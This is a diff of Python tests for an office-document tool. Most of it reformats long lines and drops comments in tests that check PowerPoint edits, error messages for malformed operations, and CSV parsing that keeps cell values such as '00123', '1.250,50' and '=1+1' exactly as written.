-    same, _ = mutate_pptx(deck, [{"op": "replace_text", "find": "nowhere", "replace": "nowhere"}], provenance=_prov())
+    same, _ = mutate_pptx(
+        deck, [{"op": "replace_text", "find": "nowhere", "replace": "nowhere"}], provenance=_prov()
+    )
     verify_office_output_invariants(same, original_bytes=deck, fmt="pptx", expected_provenance=_prov())
     before = len(inspect_pptx(deck)["slides"])
     assert len(inspect_pptx(same)["slides"]) == before
 
-    noted, _ = mutate_pptx(deck, [{"op": "set_speaker_notes", "slide_index": before - 1, "notes": "Rewritten"}], provenance=_prov())
+    noted, _ = mutate_pptx(
+        deck,
+        [{"op": "set_speaker_notes", "slide_index": before - 1, "notes": "Rewritten"}],
+        provenance=_prov(),
+    )
     with zipfile.ZipFile(io.BytesIO(noted)) as z:
         notes = [z.read(n).decode() for n in z.namelist() if n.startswith("ppt/notesSlides/notesSlide")]
     assert sum("Rewritten" in n for n in notes) == 1 and not any("Second" in n for n in notes)
@@ -1544,7 +1742,9 @@ def test_office_errors_say_what_went_wrong():
     from sandbox_mcp.office_worker import OfficeWorkerError, _safe_error_message, run_office_worker
 
     deck, _ = create_pptx(title="Deck", provenance=_prov(), sections=[{"heading": "One", "text": "Alpha"}])
-    book, _ = create_xlsx(title="Book", provenance=_prov(), tables=[{"name": "T", "columns": ["K"], "rows": [["a"]]}])
+    book, _ = create_xlsx(
+        title="Book", provenance=_prov(), tables=[{"name": "T", "columns": ["K"], "rows": [["a"]]}]
+    )
     memo, _ = create_docx(title="Memo", provenance=_prov(), sections=[{"heading": "One", "text": "Alpha"}])
 
     def refusal(data: bytes, *operations) -> str:
@@ -1557,8 +1757,13 @@ def test_office_errors_say_what_went_wrong():
     assert refusal(deck, fine, {"op": "replace_text", "old": "a", "new": "b"}) == (
         "operation 1 (replace_text) is missing `find`; fields given: new, old"
     )
-    assert refusal(book, {"op": "set_cell", "value": 1}) == "operation 0 (set_cell) is missing `cell`; fields given: value"
-    assert "operation 0 (replace_text) is missing `find`" in refusal(memo, {"op": "replace_text", "replace": "b"})
+    assert (
+        refusal(book, {"op": "set_cell", "value": 1})
+        == "operation 0 (set_cell) is missing `cell`; fields given: value"
+    )
+    assert "operation 0 (replace_text) is missing `find`" in refusal(
+        memo, {"op": "replace_text", "replace": "b"}
+    )
     assert refusal(deck, "replace_text") == "operation 0 must be an object with an `op`, not str"
     assert "unsupported PowerPoint mutation op: noop" in refusal(deck, {"op": "noop"})
 
@@ -1576,40 +1781,69 @@ def test_office_errors_say_what_went_wrong():
 
 
 def test_csv_saved_with_semicolons_is_shown_with_its_figures_whole():
-    # What Excel saves where the decimal mark is a comma. The dot in 1.250 marks thousands, so it must not become 1.25.
     data = b'Name;Amount;Units\r\nAcme;1.250,50;1.250\r\n\r\n"Beta; Co";300;=1+1\r\n'
     rows = inspect_xlsx(data, filename="eu.csv")["sheets"][0]["rows"]
     assert {c["cell"]: c["value"] for r in rows for c in r["cells"]} == {
-        "A1": "Name", "B1": "Amount", "C1": "Units",
-        "A2": "Acme", "B2": "1.250,50", "C2": "1.250",
-        "A4": "Beta; Co", "B4": "300", "C4": "=1+1",
+        "A1": "Name",
+        "B1": "Amount",
+        "C1": "Units",
+        "A2": "Acme",
+        "B2": "1.250,50",
+        "C2": "1.250",
+        "A4": "Beta; Co",
+        "B4": "300",
+        "C4": "=1+1",
     }
     shown = export_office_content(data, filename="eu.csv", table_format="markdown")["content"]
     assert "| Acme | 1.250,50 | 1.250 |" in shown
 
-    # Commas between the fields, semicolons only in the text.
-    plain = export_office_content(b"Name,Notes\nAcme,a; b\nBeta,none\n", filename="p.csv", table_format="markdown")["content"]
+    plain = export_office_content(
+        b"Name,Notes\nAcme,a; b\nBeta,none\n", filename="p.csv", table_format="markdown"
+    )["content"]
     assert "| Acme | a; b |" in plain
 
 
 def test_csv_cells_are_shown_as_the_file_has_them():
-    # DukeSheets' own import turned 1 and yes into TRUE, 00123 into 123 and 1E5 into 100000.
     written = [
-        "1", "0", "2", "-3", "0.1", "1234.5", "00123", "12345678901234567890", "123456789012345", "1E5", "1.50", "+441234",
-        "true", "yes", "no", "NaN", "2025-12-31", "31.12.2025", "1,250", "5%", "=1+1",
+        "1",
+        "0",
+        "2",
+        "-3",
+        "0.1",
+        "1234.5",
+        "00123",
+        "12345678901234567890",
+        "123456789012345",
+        "1E5",
+        "1.50",
+        "+441234",
+        "true",
+        "yes",
+        "no",
+        "NaN",
+        "2025-12-31",
+        "31.12.2025",
+        "1,250",
+        "5%",
+        "=1+1",
     ]
     data = ("Name,Code\n" + "".join(f'r,"{v}"\n' for v in written)).encode()
-    cells = {c["cell"]: c for r in inspect_xlsx(data, filename="ids.csv")["sheets"][0]["rows"] for c in r["cells"]}
+    cells = {
+        c["cell"]: c for r in inspect_xlsx(data, filename="ids.csv")["sheets"][0]["rows"] for c in r["cells"]
+    }
     assert [cells[f"B{i}"]["formatted"] for i in range(2, len(written) + 2)] == written
-    # Plain numbers are still numbers, and nothing else is.
     values = [cells[f"B{i}"]["value"] for i in range(2, len(written) + 2)]
     assert values == [1.0, 0.0, 2.0, -3.0, 0.1, 1234.5, *written[6:]]
     assert not any(isinstance(v, bool) for v in values)
     shown = export_office_content(data, filename="ids.csv", table_format="markdown")["content"]
     assert all(f"| r | {v} |" in shown for v in written)
 
-    # Blank lines count, as in Excel, and a row may be shorter or longer than the others.
     rows = inspect_xlsx(b"a,b\n\n1,2,3\nx\n", filename="gaps.csv")["sheets"][0]["rows"]
     assert [(c["cell"], c["value"]) for r in rows for c in r["cells"]] == [
-        ("A1", "a"), ("B1", "b"), ("A3", 1.0), ("B3", 2.0), ("C3", 3.0), ("A4", "x"),
+        ("A1", "a"),
+        ("B1", "b"),
+        ("A3", 1.0),
+        ("B3", 2.0),
+        ("C3", 3.0),
+        ("A4", "x"),
     ]
